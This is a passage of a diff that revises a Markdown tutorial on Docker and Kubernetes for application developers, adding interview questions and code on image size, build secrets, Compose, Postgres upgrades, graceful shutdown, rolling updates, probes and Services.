+A note on numbers: `docker images` shows the unpacked size on disk. A registry shows the *compressed* size, which is what a node downloads, and it is about four times smaller here. Compare only numbers of the same kind.
 
 **Answer — inspect image size reduction**
 
+```javascript
+// Disk size in MB, measured with "docker images"
+const sizes = { node: { single: 1850, multi: 258 }, go: { single: 1360, multi: 14.6 } };
+
+for (const [lang, { single, multi }] of Object.entries(sizes)) {
+  console.log(`${lang}: ${single} -> ${multi} MB (${((1 - multi / single) * 100).toFixed(1)}% smaller)`);
+}
+// node: 1850 -> 258 MB (86.1% smaller)
+// go: 1360 -> 14.6 MB (98.9% smaller)
+```
+
 ```python
 stages = {
-    "single_stage_mb": 940,
-    "multi_stage_slim_mb": 145,
-    "multi_stage_distroless_go_mb": 18,
+    "single_stage_mb": 1850,
+    "multi_stage_alpine_mb": 258,
 }
-savings_pct = (1 - stages["multi_stage_slim_mb"] / stages["single_stage_mb"]) * 100
-print(f"Slim reduction: {savings_pct:.1f}%")   # Slim reduction: 84.6%
+savings_pct = (1 - stages["multi_stage_alpine_mb"] / stages["single_stage_mb"]) * 100
+print(f"Reduction: {savings_pct:.1f}%")   # Reduction: 86.1%
+```
+
+**Interview question**
+
+*A security scan reports that your public image contains an npm token. The Dockerfile has `ARG NPM_TOKEN`, writes it to `.npmrc`, runs `npm ci`, and deletes `.npmrc` in the next line. The author says: "but I delete the file". What is exposed, and what do you do, in which order?*
+
+1. **The file is still there.** The layer that created `.npmrc` was finished before the next `RUN` started. Deleting it later only hides it (§18). Anyone can unpack that layer.
+2. **The argument is there too**, in the build history. Even if everything happened in one `RUN`, the token would still be visible.
+3. **First revoke the token.** The image is public and may be copied anywhere, so deleting the tag does not help.
+4. **Then fix the build** with a secret mount, rebuild, and delete the old tags.
+5. **Then prevent it**: use a read-only token that can only install, and scan images in CI (`trivy image --scanners secret`).
+
+**Answer — reproduce the leak with a harmless value**
+
+```bash
+printf 'FROM alpine:3.23\nARG NPM_TOKEN\nRUN echo installing\n' \
+  | docker build --build-arg NPM_TOKEN=demo-value -t argtest -
+docker history --no-trunc argtest --format '{{.CreatedBy}}' | head -2
+# RUN |1 NPM_TOKEN=demo-value /bin/sh -c echo installing # buildkit
+# ARG NPM_TOKEN=demo-value
 ```
 
 <a id="7-ports-volumes-compose"></a>
 
 ## 7. Ports, Volumes & Docker Compose
 
-- **Bind address** `0.0.0.0` inside container <!-- great -->
+- **Bind address** `0.0.0.0 inside the container` <!-- great -->
 - **Publish flag** `-p host:container` <!-- good -->
 - **Data persistence** `named volumes` <!-- great -->
 
 Two surprises trip up every developer running their first container:
 
 1. **Networking**: Inside a container, `127.0.0.1` (`localhost`) refers to *the container itself*, not your laptop. Your server must bind to `0.0.0.0` inside the container, and you publish it with `-p 8080:8000` (host port `8080` → container port `8000`).
-2. **Storage**: Because a container's writable layer disappears when the container is removed, databases and uploaded files must live in a **named volume** (managed by Docker, survives container restarts) or a **bind mount** (maps a host directory directly into the container for local hot-reload).
+2. **Storage**: Because a container's writable layer disappears when the container is removed, databases and uploaded files must live in a **named volume** (managed by Docker, survives when the container is deleted and recreated) or a **bind mount** (maps a host directory directly into the container for local hot-reload).
 
 **Docker Compose** puts your entire local stack — app, Postgres, Redis, environment variables, ports, volumes, and an isolated private DNS network where containers reach each other by service name (`postgres:5432`, `redis:6379`) — into one version-controlled `compose.yaml`.
 
@@ -542,6 +806,8 @@ Two surprises trip up every developer running their first container:
 > **Picture it — a power strip with labelled sockets**
 >
 > Instead of running five fragile `docker run` commands from memory every morning, `compose.yaml` is a single wired power strip: flip one switch (`docker compose up`) and your app, database, and cache all power on, plug into the same private network, and mount their persistent drives automatically.
+
+> **Diagram:** `port-path` — A published port reaches the container's eth0, never its loopback. Browser → `localhost:8080` → Docker forwards to `172.17.0.2:8000` → the server on `0.0.0.0:8000` answers; a server on `127.0.0.1:8000` resets the connection.
 
 > **Interactive animation:** `port-mapping` — rendered by the page script in the HTML version.
 
@@ -566,13 +832,13 @@ services:
         condition: service_started
 
   db:
-    image: postgres:16-alpine
+    image: postgres:18-alpine
     environment:
       POSTGRES_USER: app
       POSTGRES_PASSWORD: devpass
       POSTGRES_DB: appdb
     volumes:
-      - pgdata:/var/lib/postgresql/data
+      - pgdata:/var/lib/postgresql     # 18 and newer; up to 17 it was /var/lib/postgresql/data
     healthcheck:
       test: ["CMD-SHELL", "pg_isready -U app -d appdb"]
       interval: 3s
@@ -580,7 +846,7 @@ services:
       retries: 10
 
   cache:
-    image: redis:7-alpine
+    image: redis:8-alpine
 
 volumes:
   pgdata:
@@ -589,17 +855,16 @@ volumes:
 ```bash
 # Start the entire stack in the background
 docker compose up -d --build
-# [+] Running 3/3
-#  ✔ Container app-db-1     Healthy
-#  ✔ Container app-cache-1  Started
-#  ✔ Container app-api-1    Started
+#  Container app-db-1     Healthy
+#  Container app-cache-1  Started
+#  Container app-api-1    Started
 
 # Tear down containers while keeping Postgres data safe in pgdata volume
 docker compose down
-# [+] Running 3/3
-#  ✔ Container app-api-1    Removed
-#  ✔ Container app-cache-1  Removed
-#  ✔ Container app-db-1     Removed
+#  Container app-api-1    Removed
+#  Container app-cache-1  Removed
+#  Container app-db-1     Removed
+# "down -v" would also delete the pgdata volume, and with it your database
 ```
 
 - **Strength — zero-friction onboarding** A new developer clones the repo, runs `docker compose up`, and gets the exact same Postgres and Redis versions used in production within 60 seconds.
@@ -613,7 +878,7 @@ docker compose down
 
 *Your FastAPI container is running (`docker ps` shows `Up 2 minutes` and `0.0.0.0:8000->8000/tcp`), yet `curl http://localhost:8000/health` returns `Empty reply from server` or `Connection reset by peer`. What is the most likely bug?*
 
-The server inside the container is almost certainly listening on `127.0.0.1:8000` (the default for many dev servers like Flask, Vite, and uvicorn) instead of `0.0.0.0:8000`. Because the container has its own network namespace, Docker's port forwarder arrives on the container's `eth0` interface, which `127.0.0.1` rejects. Binding to `0.0.0.0` fixes it immediately.
+The server inside the container is almost certainly listening on `127.0.0.1:8000` (the default for many dev servers like Flask, Vite, and uvicorn) instead of `0.0.0.0:8000`. Because the container has its own network namespace, Docker's port forwarder delivers the connection to the container's `eth0` address, where nobody listens, so the connection is reset. Bind to `0.0.0.0` and it works. (`127.0.0.1` inside the container is only reachable from inside that container.)
 
 **Answer — verify container bind address**
 
@@ -624,18 +889,51 @@ docker exec api ss -tlnp
 # LISTEN  0       128     0.0.0.0:8000         0.0.0.0:*
 ```
 
+**Interview question**
+
+*Your Compose file has used `postgres:16-alpine` for a year with the volume `pgdata:/var/lib/postgresql/data`. You change the tag to `18-alpine` and run `docker compose up -d`. The database container exits immediately. Two things changed. Which, and how do you upgrade without losing the data?*
+
+1. **The files are from another major version.** Postgres can never start on the data directory of a different major version. With 17 you would see `FATAL: database files are incompatible with server`.
+2. **The image moved its data directory.** Since version 18 the official image stores data in `/var/lib/postgresql/18/docker` and expects the volume at `/var/lib/postgresql`. It refuses to start when it finds the old mount, so that you do not silently get an empty database.
+3. **Nothing is lost.** The volume still holds the version 16 files. Set the tag back to `16-alpine` and the old database is there again.
+4. **Upgrade path for a small database**: dump with the old version, start the new version with a *new* volume, restore. For a large one use `pg_upgrade`.
+5. **The lesson for tags**: a major version tag of a database is part of your data format. Never use `postgres:latest`, because then this happens on a random day.
+
+**Answer — dump and restore into a new volume**
+
+```bash
+# 1. Still on 16: write a dump to the host
+docker compose exec -T db pg_dumpall -U app > dump.sql
+docker compose down                       # keeps the old volume
+
+# 2. In compose.yaml: image postgres:18-alpine, volume pgdata18:/var/lib/postgresql
+docker compose up -d --wait db
+
+# 3. Restore, check, and only then delete the old volume
+docker compose exec -T db psql -U app -d postgres < dump.sql   # "app already exists" errors are harmless
+docker volume rm app_pgdata
+```
+
 <a id="8-docker-debugging"></a>
 
 ## 8. Signals, Graceful Shutdown & Debugging Containers
 
-- **Stop signal** `SIGTERM` → wait 10s → `SIGKILL` <!-- great -->
+- **Stop sequence** `SIGTERM → wait 10 s → SIGKILL` <!-- great -->
 - **Exec form** `CMD ["node", "server.js"]` <!-- great -->
-- **Exit 137** `SIGKILL` / OOMKilled <!-- bad -->
+- **Exit 137** `killed by SIGKILL` <!-- bad -->
 
 When Docker or Kubernetes stops a container, it sends `SIGTERM` to **PID 1** inside the container, waits a grace period (10s in Docker, 30s in Kubernetes), and then sends an uncatchable `SIGKILL` (exit code `137`). Two classic developer mistakes break graceful shutdown:
 
-1. **Using shell form (`CMD node server.js`) instead of exec form (`CMD ["node", "server.js"]`)**: Shell form spawns `/bin/sh -c` as PID 1, and `/bin/sh` does *not* forward `SIGTERM` to your app! Your container hangs for 10–30 seconds on every deploy and then gets brutally killed mid-request.
+1. **Using shell form (`CMD node server.js`) instead of exec form (`CMD ["node", "server.js"]`)**: Shell form runs your app through `/bin/sh -c`. The shell becomes PID 1 and does *not* forward `SIGTERM` to your app, so the container waits out the whole grace period and is then killed in the middle of requests. (Some shells, such as the one in Alpine, replace themselves when the line is one simple command. Do not rely on it: with a pipe, with another command after yours, or on a Debian base image the shell stays.)
 2. **Not handling `SIGTERM` in app code**: Your server must catch `SIGTERM`, stop accepting new connections, finish in-flight requests, close database pools, and exit with code `0`.
+
+There is one more rule that surprises people: **PID 1 is special**. For a normal process, `SIGTERM` without a handler means "terminate". For PID 1 of a container the kernel ignores every signal that has no handler. So exec form alone is not enough; the handler is what makes the difference. The same tiny Node server, stopped with `docker stop`:
+
+```text
+CMD ["node","server.js"], no SIGTERM handler      10.2 s   exit 137  (SIGKILL)
+CMD ["node","graceful.js"], handler installed      0.2 s   exit 0
+docker run --init …, no SIGTERM handler            0.2 s   exit 143  (128 + 15)
+```
 
 > **Analogy** 🍽️
 >
@@ -645,7 +943,40 @@ When Docker or Kubernetes stops a container, it sends `SIGTERM` to **PID 1** ins
 
 > **Interactive animation:** `signals-pid1` — rendered by the page script in the HTML version.
 
+> **Diagram:** `stop-timeline` — docker stop: 0.2 seconds with a handler, 10 seconds without. SIGTERM at 0 s; with a handler: drain, exit 0. Without: nothing happens until SIGKILL at 10 s, exit 137.
+
 > **Interactive animation:** `debug-container` — rendered by the page script in the HTML version.
+
+**Code — a server that really drains**
+
+```javascript
+import http from "node:http";
+
+const server = http.createServer((req, res) => {
+  setTimeout(() => res.end("done"), 200);          // a request that takes 200 ms
+});
+
+const shutdown = (signal) => {
+  console.log(`${signal}: no new connections, finishing open requests`);
+  server.close(() => {                             // called when the last response is sent
+    console.log("all requests finished, exit 0");
+    process.exit(0);                               // close the database pool before this line
+  });
+  setTimeout(() => process.exit(1), 8000).unref(); // safety net, shorter than the grace period
+};
+process.on("SIGTERM", () => shutdown("SIGTERM"));
+
+// Demo: one request is running when the signal arrives
+server.listen(0, () => {
+  fetch(`http://127.0.0.1:${server.address().port}/`)
+    .then((r) => r.text())
+    .then((body) => console.log("client received:", body));
+  setTimeout(() => process.kill(process.pid, "SIGTERM"), 100);
+});
+// SIGTERM: no new connections, finishing open requests
+// client received: done
+// all requests finished, exit 0
+```
 
 ```python
 import signal, sys
@@ -667,7 +998,8 @@ print("Shutting down cleanly:", shutting_down)   # Shutting down cleanly: True
 
 ```bash
 # 4-step debugging checklist when a container won't start
-# 1. Check status and exit code (0=ok, 1=app error, 137=OOM/SIGKILL, 139=segfault)
+# 1. Check status and exit code (0=ok, 1=app error, 127=command not found,
+#    137=SIGKILL or out of memory, 139=segfault, 255=could not execute, often wrong CPU type)
 docker ps -a --format "table {{.Names}}\t{{.Status}}"
 # NAMES   STATUS
 # api     Exited (1) 12 seconds ago
@@ -690,13 +1022,13 @@ docker run --rm -it --entrypoint /bin/sh acme/api:dev
 
 > **Warning**
 >
-> **Writing logs to `/var/log/app.log` inside a container makes `docker logs` blind and slowly fills the node's disk.** Always log to `stdout` and `stderr`; let the container runtime handle log rotation and shipping.
+> **Writing logs to `/var/log/app.log` inside a container makes `docker logs` blind and slowly fills the disk.** Always log to `stdout` and `stderr`. On a plain Docker host you must also switch on rotation, because the default `json-file` driver keeps everything forever: set `"log-opts": { "max-size": "10m", "max-file": "3" }` in `/etc/docker/daemon.json`. In Kubernetes the kubelet rotates container logs for you.
 
 **Interview question**
 
 *Every time you deploy your Node.js app, `docker stop` takes exactly 10 seconds before exiting with code 137, and users see 502 errors. What are the two things you check first?*
 
-First, check the `Dockerfile` `CMD`/`ENTRYPOINT`: if it uses shell form (`CMD npm start` or `CMD node server.js`), `/bin/sh` or `npm` is PID 1 and swallows `SIGTERM`. Switch to exec form (`CMD ["node", "server.js"]`). Second, check whether the Node process actually registers a `process.on("SIGTERM", ...)` listener that calls `server.close()` and closes open keep-alive sockets before exiting with `0`.
+First, check the `Dockerfile` `CMD`/`ENTRYPOINT`: if it uses shell form or starts through a wrapper (`CMD npm start`), a shell or `npm` is PID 1 and your app may never see the `SIGTERM`. Switch to exec form (`CMD ["node", "server.js"]`). Second, check whether the Node process actually registers a `process.on("SIGTERM", ...)` listener that calls `server.close()` and closes open keep-alive sockets before exiting with `0`.
 
 **Answer — Node.js graceful shutdown handler**
 
@@ -712,24 +1044,45 @@ shutdown("SIGTERM");
 console.log("Accepting new traffic:", accepting);   // Accepting new traffic: false
 ```
 
+**Interview question**
+
+*A colleague already uses exec form. `docker exec api ps` shows `node server.js` as PID 1, so the signal clearly reaches Node. Still every stop takes ten seconds and ends with 137. On the laptop, `kill <pid>` ends the same program immediately. Why the difference, and what are the two possible fixes?*
+
+1. **On the laptop** the process is a normal process. It has no handler for `SIGTERM`, so the kernel applies the default action: terminate.
+2. **In the container** it is PID 1 of its PID namespace. The kernel protects PID 1: a signal without a handler is simply dropped. After ten seconds Docker sends `SIGKILL`, which cannot be ignored: 137.
+3. **Fix A, the right one for a server**: install a handler that drains and exits (see the code in the theory part). You get exit code 0 and no broken requests.
+4. **Fix B, for tools you cannot change**: run a tiny init as PID 1 with `docker run --init`, or `tini` in the image. The init forwards the signal and your process is no longer PID 1, so the default action works again. You get a fast stop with exit code 143, but open requests are still cut off.
+
+**Answer — see both effects**
+
+```bash
+docker run -d --name api node:26-alpine node -e 'setInterval(() => {}, 1000)'
+time docker stop api                                 # real 0m10.2s
+docker inspect api --format '{{.State.ExitCode}}'    # 137
+
+docker run -d --init --name api2 node:26-alpine node -e 'setInterval(() => {}, 1000)'
+time docker stop api2                                # real 0m0.2s
+docker inspect api2 --format '{{.State.ExitCode}}'   # 143
+```
+
 <a id="unit-3"></a>
 
 ## Unit 3 — Kubernetes for Developers
 
-The six Kubernetes objects an application developer actually writes — Deployments, Pods, Probes, Resources, ConfigMaps/Secrets, and Services/Ingress — built on one unifying idea: the reconciliation loop.
+What an application developer actually writes in Kubernetes — Deployments with probes and resources, ConfigMaps and Secrets, Services, and HTTP routes — built on one unifying idea: the reconciliation loop.
 
 <a id="9-k8s-reconcile"></a>
 
 ## 9. Kubernetes & the Reconciliation Loop
 
 - **Model** `declarative` <!-- great -->
-- **You write** `spec` (desired state) <!-- great -->
-- **Cluster reports** `status` (actual state) <!-- good -->
+- **You write** `spec (desired state)` <!-- great -->
+- **Cluster reports** `status (actual state)` <!-- good -->
 - **Debugging** `compare spec vs status` <!-- great -->
 
 Docker runs containers on *one* machine. Kubernetes solves what happens when you have many machines and multiple copies of your service: scheduling pods onto healthy nodes, replacing crashed containers automatically, routing traffic when IPs change, and rolling out new versions without downtime.
 
-Everything in Kubernetes runs on one mechanism: the **reconciliation loop**. You submit YAML declaring your *desired state* (`spec`) to the API server, which stores it in `etcd`. Independent **controllers** constantly watch the API server, compare `spec` (what you asked for) against `status` (what is currently true), and take the smallest action to close the gap — forever.
+Everything in Kubernetes runs on one mechanism: the **reconciliation loop**. You submit YAML declaring your *desired state* (`spec`) to the API server, which stores it in `etcd`. Independent **controllers** constantly watch the API server, compare `spec` (what you asked for) with what really exists, act to close the gap, and write the result into `status` — forever.
 
 > **Analogy** 🌡️
 >
@@ -738,6 +1091,8 @@ Everything in Kubernetes runs on one mechanism: the **reconciliation loop**. You
 > A light switch is imperative: you flip it on, and if someone turns it off, it stays off. A thermostat is declarative: you set it to 21°C, and it continuously measures the room and nudges the heater. Open a window (a node dies) and the thermostat does not panic — it simply works until the room is 21°C again.
 
 > **Interactive animation:** `k8s-reconcile` — rendered by the page script in the HTML version.
+
+> **Diagram:** `ownership-chain` — One apply, four controllers, each owns one step. You write a Deployment → Deployment controller creates a ReplicaSet → ReplicaSet controller creates Pods → Scheduler picks a node → kubelet starts the container; the EndpointSlice controller adds Ready Pods to the Service.
 
 ```yaml
 # Every Kubernetes object shares this exact four-field skeleton
@@ -803,6 +1158,29 @@ while len(actual_pods) < desired_replicas:
 print("Converged:", actual_pods)   # Converged: ['api-1', 'api-2', 'api-3']
 ```
 
+**Interview question**
+
+*One of six Pods of a Deployment behaves strangely: it uses a lot of memory and answers slowly. You want to stop traffic to it at once, keep it running for investigation, and keep full capacity. You are allowed one `kubectl` command. Which one, and why does it work?*
+
+1. **Change the label**: `kubectl label pod <pod> app=orders-api-quarantine --overwrite`.
+2. **The Service** selects Pods by label. The Pod no longer matches, so it leaves the EndpointSlice and gets no new requests.
+3. **The ReplicaSet** also selects by label. It now counts five Pods instead of six and creates a replacement.
+4. **The strange Pod keeps running**, because no controller owns it any more. You can take a heap dump, read `/proc`, or attach a debug container as long as you like. Delete it by hand when you are finished.
+5. **What this shows**: Kubernetes objects are not nested in each other. They are connected only by labels and by controllers that keep counting.
+
+**Answer — what the cluster shows a few seconds later**
+
+```bash
+kubectl label pod orders-api-5ff67cf47f-87mds app=orders-api-quarantine --overwrite
+# pod/orders-api-5ff67cf47f-87mds labeled
+
+kubectl get pods -L app
+# NAME                          READY   STATUS    RESTARTS   AGE   APP
+# orders-api-5ff67cf47f-6bzbm   1/1     Running   0          5s    orders-api
+# orders-api-5ff67cf47f-87mds   1/1     Running   0          8m    orders-api-quarantine
+# orders-api-5ff67cf47f-8xwql   1/1     Running   0          8m    orders-api
+```
+
 <a id="10-pods-deployments"></a>
 
 ## 10. Pods, Deployments & Rolling Updates
@@ -831,6 +1209,7 @@ metadata:
 spec:
   replicas: 4
   revisionHistoryLimit: 5
+  progressDeadlineSeconds: 300   # Report the rollout as failed after 5 min without progress
   strategy:
     type: RollingUpdate
     rollingUpdate:
@@ -875,7 +1254,7 @@ kubectl rollout undo deployment/orders-api
 
 *With `replicas: 4`, `maxSurge: 1`, and `maxUnavailable: 0`, what is the maximum number of Pods running during a rolling update, and what happens if the first new Pod never becomes Ready?*
 
-At most `4 + 1 = 5` Pods run simultaneously (`4` old Ready Pods plus `1` new Pod starting up). If the new Pod fails its readiness probe, the rollout **freezes right there**: Kubernetes refuses to terminate any of the 4 healthy old Pods, so production stays 100% available while your CI/CD pipeline times out and alerts you.
+The Deployment controller allows at most `4 + 1 = 5` Pods: four old Ready Pods plus one new Pod that is starting. (Old Pods that are already *terminating* are not counted, so for a short time the node can hold a few more. Leave some spare room.) If the new Pod never becomes Ready, the rollout **freezes right there**: Kubernetes does not remove any of the four healthy old Pods, so users notice nothing. After `progressDeadlineSeconds` (default 600) the Deployment gets the condition `Progressing=False` and `kubectl rollout status` ends with an error, which is what makes your pipeline fail. Kubernetes does **not** roll back by itself.
 
 **Answer — compute rolling update bounds**
 
@@ -884,6 +1263,44 @@ replicas, max_surge, max_unavail = 4, 1, 0
 max_total = replicas + max_surge
 min_ready = replicas - max_unavail
 print(f"Max pods: {max_total}, Min ready: {min_ready}")   # Max pods: 5, Min ready: 4
+```
+
+**Interview question**
+
+*You wrote no `strategy` block at all, so the defaults `maxSurge: 25%` and `maxUnavailable: 25%` apply. How many Pods can be missing and how many can be extra during a rollout with 4 replicas, with 10 replicas, and with 1 replica?*
+
+1. **The rounding rule**: `maxSurge` is rounded **up**, `maxUnavailable` is rounded **down**.
+2. **4 replicas**: 1 extra and 1 missing. For a moment only three Pods serve traffic: 75% of your capacity.
+3. **10 replicas**: 2.5 becomes 3 extra and 2 missing, so 8 Pods must always be available.
+4. **1 replica**: 0.25 becomes 1 extra and 0 missing. The new Pod must be Ready before the old one goes, so even one replica rolls without a gap (but it does not survive a node failure).
+5. **When it matters**: with 25% missing, a service that runs at 85% load in peak time is overloaded during every deploy. For user-facing services set `maxUnavailable: 0`.
+
+**Answer — the rounding in code**
+
+```javascript
+const limits = (replicas, surgePct = 25, unavailablePct = 25) => {
+  const surge = Math.ceil((replicas * surgePct) / 100);
+  const unavailable = Math.floor((replicas * unavailablePct) / 100);
+  return { maxPods: replicas + surge, minAvailable: replicas - unavailable };
+};
+
+for (const n of [1, 4, 10]) console.log(n, limits(n));
+// 1 { maxPods: 2, minAvailable: 1 }
+// 4 { maxPods: 5, minAvailable: 3 }
+// 10 { maxPods: 13, minAvailable: 8 }
+```
+
+**Answer — what a frozen rollout looks like**
+
+```bash
+kubectl rollout status deployment/orders-api
+# Waiting for deployment "orders-api" rollout to finish: 1 out of 2 new replicas have been updated...
+# error: deployment "orders-api" exceeded its progress deadline
+kubectl get pods -l app=orders-api
+# NAME                          READY   STATUS             RESTARTS   AGE
+# orders-api-5dbd6557bb-xvsnb   0/1     ImagePullBackOff   0          30s
+# orders-api-5ff67cf47f-87mds   1/1     Running            0          79s
+# orders-api-5ff67cf47f-8xwql   1/1     Running            0          79s
 ```
 
 <a id="11-probes-resources"></a>
@@ -910,6 +1327,8 @@ Most "our Kubernetes deploy dropped traffic" incidents come from missing or misc
 
 > **Interactive animation:** `probes` — rendered by the page script in the HTML version.
 
+> **Diagram:** `requests-limits` — The scheduler looks at requests, the kernel at limits. One container on a scale of 0–512 MiB: request 256 (reserved), usage 310 (allowed, first in line for eviction), limit 512 (OOM kill, exit 137).
+
 > **Interactive animation:** `resources-qos` — rendered by the page script in the HTML version.
 
 ```yaml
@@ -920,7 +1339,7 @@ containers:
       - containerPort: 8000
     resources:
       requests:
-        cpu: "250m"         # 0.25 vCPU guaranteed by scheduler
+        cpu: "250m"         # 0.25 CPU core reserved by the scheduler
         memory: "256Mi"     # 256 MiB reserved on node
       limits:
         memory: "512Mi"     # Hard cap: exceeding triggers OOMKilled (Exit 137)
@@ -955,13 +1374,55 @@ kubectl describe pod orders-api-7f9b6c-x2k9p | grep -A 5 "Last State"
 >
 > **Never check downstream dependencies (Postgres, Redis, third-party APIs) in a `livenessProbe`.** If Postgres blips for 10 seconds, every Pod fails liveness, Kubernetes restarts your whole fleet simultaneously, and when Postgres recovers it gets crushed by a thundering herd of cold starts.
 
+### Changing CPU and memory without a restart
+
+Until recently, new `requests` or `limits` always meant a new Pod. Since Kubernetes 1.35 the **in-place resize** is stable: you change the resources of a *running* Pod and the kubelet adjusts the cgroup.
+
+1. **What it is good for**: give a Pod that is close to its memory limit more room during an incident, or give a database a larger CPU share at peak time, without losing connections.
+2. **What it does not do**: it changes this one Pod. The next Pod from the Deployment has the old values, so put the same change into Git as well.
+3. **It can be refused**: if the node has no room, the Pod shows the condition `PodResizePending` with the reason `Deferred` (try again later) or `Infeasible` (can never work here).
+4. **Your runtime may not notice**: a JVM that chose its heap size at start does not use the new memory. Set `resizePolicy` to `RestartContainer` for memory in that case.
+
+```bash
+kubectl patch pod orders-api-5ff67cf47f-87mds --subresource resize --patch \
+  '{"spec":{"containers":[{"name":"api","resources":{"requests":{"memory":"256Mi"},"limits":{"memory":"768Mi"}}}]}}'
+# pod/orders-api-5ff67cf47f-87mds patched
+
+kubectl get pod orders-api-5ff67cf47f-87mds \
+  -o jsonpath='{.status.containerStatuses[0].restartCount} {.status.containerStatuses[0].resources.limits}'
+# 0 {"memory":"768Mi"}
+```
+
 **Interview question**
 
 *What is the difference between `/healthz` (liveness) and `/readyz` (readiness) in your application code?*
 
-`/healthz` should be cheap and local: it returns `200 OK` if the event loop / process itself is alive and not deadlocked. `/readyz` returns `200 OK` only when the app has finished warming caches, loaded config, can reach critical dependencies, and is *not* currently draining after `SIGTERM`. Returning `503` from `/readyz` gracefully pulls the Pod out of rotation without restarting it.
+`/healthz` should be cheap and local: it returns `200 OK` if the event loop / process itself is alive and not deadlocked. `/readyz` returns `200 OK` only when the app has finished warming caches, loaded config, opened its first database connection, and is *not* currently draining after `SIGTERM`. Returning `503` from `/readyz` takes the Pod out of rotation without restarting it.
+
+Be careful with checking a *shared* database on every readiness call. If the database is down, every replica becomes "not ready" at the same moment, the Service has no endpoints, and users get a plain connection error instead of your friendly error page or the parts of the site that work without the database. A common middle way: check dependencies until the app was ready once, then report only problems of this Pod itself.
 
 **Answer — separate `/healthz` and `/readyz` logic**
+
+```javascript
+const state = { everReady: false, draining: false };
+let dbReachable = false;
+const pingDatabase = () => dbReachable;
+
+const healthz = () => 200;                       // the process can answer, nothing else
+const readyz = () => {
+  if (state.draining) return 503;                // set by the SIGTERM handler
+  if (!state.everReady) state.everReady = pingDatabase();
+  return state.everReady ? 200 : 503;            // later database problems do not remove all Pods
+};
+
+console.log("starting:", healthz(), readyz());   // starting: 200 503
+dbReachable = true;
+console.log("warm:", healthz(), readyz());       // warm: 200 200
+dbReachable = false;
+console.log("db down:", healthz(), readyz());    // db down: 200 200
+state.draining = true;
+console.log("draining:", healthz(), readyz());   // draining: 200 503
+```
 
 ```python
 state = {"booted": True, "draining": False, "db_ok": False}
@@ -978,6 +1439,29 @@ print("Liveness /healthz:", healthz())    # Liveness /healthz: 200
 print("Readiness /readyz:", readyz())     # Readiness /readyz: 503
 ```
 
+**Interview question**
+
+*A Java service needs about 70 seconds to start. Its probes are: `startupProbe` with `periodSeconds: 2` and `failureThreshold: 30`, and a `livenessProbe` with the defaults. The Pod restarts forever, although the application log shows no error, only the start-up messages again and again. What is wrong, and why is a longer `initialDelaySeconds` on the liveness probe the weaker fix?*
+
+1. **Do the arithmetic**: the startup probe allows `30 × 2 = 60` seconds. The app needs 70. After 60 seconds the kubelet kills the container, and the next start is not faster.
+2. **How you see it**: `kubectl describe pod` shows `Startup probe failed` followed by `Container api failed startup probe, will be restarted`. The exit code is 137 or 143, not an application error.
+3. **Fix**: raise the threshold with a margin for slow days, for example `failureThreshold: 60` (120 seconds). The probe ends as soon as it succeeds once, so a large value costs nothing on a fast start.
+4. **Why not `initialDelaySeconds`**: that is a *fixed* wait. With 90 seconds, a Pod that starts in 40 is not watched for another 50, and on a slow node 90 may still be too short. The startup probe adapts, the delay does not.
+
+**Answer — does the probe budget cover the start-up time?**
+
+```javascript
+const budget = ({ periodSeconds, failureThreshold }) => periodSeconds * failureThreshold;
+const startSeconds = 70;
+
+for (const p of [{ periodSeconds: 2, failureThreshold: 30 }, { periodSeconds: 2, failureThreshold: 60 }]) {
+  const b = budget(p);
+  console.log(`${b}s budget:`, b > startSeconds ? "starts" : "killed again and again");
+}
+// 60s budget: killed again and again
+// 120s budget: starts
+```
+
 <a id="12-k8s-config-networking"></a>
 
 ## 12. ConfigMaps, Secrets, Services & Ingress
@@ -985,11 +1469,11 @@ print("Readiness /readyz:", readyz())     # Readiness /readyz: 503
 - **ConfigMap** `non-sensitive config` <!-- good -->
 - **Secret** `base64, NOT encrypted` <!-- ok -->
 - **Service** `stable DNS + load balancer` <!-- great -->
-- **Ingress** `HTTP host/path routing + TLS` <!-- great -->
+- **Gateway API / Ingress** `HTTP host/path routing + TLS` <!-- great -->
 
 Because images are immutable, you inject environment-specific settings at runtime via **ConfigMaps** (plain key-value settings or config files) and **Secrets** (API keys, DB passwords, TLS certs). Note that Kubernetes `Secret` YAML is only *base64-encoded*, not encrypted — never commit raw `Secret` YAML to Git.
 
-Because Pods get a brand-new IP address every time they restart, no service ever calls a Pod IP directly. A **Service** (`ClusterIP`) gives a group of matching Pods one stable virtual IP and internal DNS name (`orders-api.prod.svc.cluster.local`), automatically tracking only **Ready** Pods via `EndpointSlice` objects. To expose HTTP/HTTPS traffic from the internet into the cluster, an **Ingress** (or Gateway API) terminates TLS and routes by hostname and URL path to the right Service.
+Because Pods get a brand-new IP address every time they restart, no service ever calls a Pod IP directly. A **Service** (`ClusterIP`) gives a group of matching Pods one stable virtual IP and internal DNS name (`orders-api.prod.svc.cluster.local`), automatically tracking only **Ready** Pods via `EndpointSlice` objects. To bring HTTP/HTTPS traffic from the internet into the cluster, an **Ingress** or its successor, the **Gateway API**, terminates TLS and routes by hostname and URL path to the right Service. Both are only *descriptions*; a controller that you install does the real work.
 
 > **Analogy** ☎️
 >
@@ -1002,7 +1486,7 @@ Because Pods get a brand-new IP address every time they restart, no service ever
 > **Interactive animation:** `k8s-networking` — rendered by the page script in the HTML version.
 
 ```yaml
-# Service + Ingress wiring external HTTPS traffic to Ready pods on port 8000
+# Service + Ingress: route external HTTP traffic to Ready pods on port 8000
 apiVersion: v1
 kind: Service
 metadata:
@@ -1019,7 +1503,7 @@ kind: Ingress
 metadata:
   name: orders-ingress
 spec:
-  ingressClassName: nginx
+  ingressClassName: traefik      # the controller that is installed in your cluster
   rules:
     - host: api.acme.com
       http:
@@ -1034,10 +1518,11 @@ spec:
 ```
 
 ```bash
-# Check that your Service actually matched Ready pods (empty = selector mismatch!)
-kubectl get endpoints orders-api
-# NAME         ENDPOINTS                                       AGE
-# orders-api   10.244.1.14:8000,10.244.2.9:8000                4d
+# Check that your Service actually matched Ready pods (<unset> = no Pod matches the selector)
+kubectl get endpointslices -l kubernetes.io/service-name=orders-api
+# NAME               ADDRESSTYPE   PORTS   ENDPOINTS                AGE
+# orders-api-cv95r   IPv4          8000    10.244.1.14,10.244.2.9   4d
+# "kubectl get endpoints" still works, but prints a deprecation warning since 1.33
 
 # Injecting ConfigMap & Secret keys into a container via envFrom or valueFrom
 kubectl create configmap api-config --from-literal=LOG_LEVEL=info --dry-run=client -o yaml | head -6
@@ -1054,7 +1539,59 @@ kubectl create configmap api-config --from-literal=LOG_LEVEL=info --dry-run=clie
 
 > **Warning**
 >
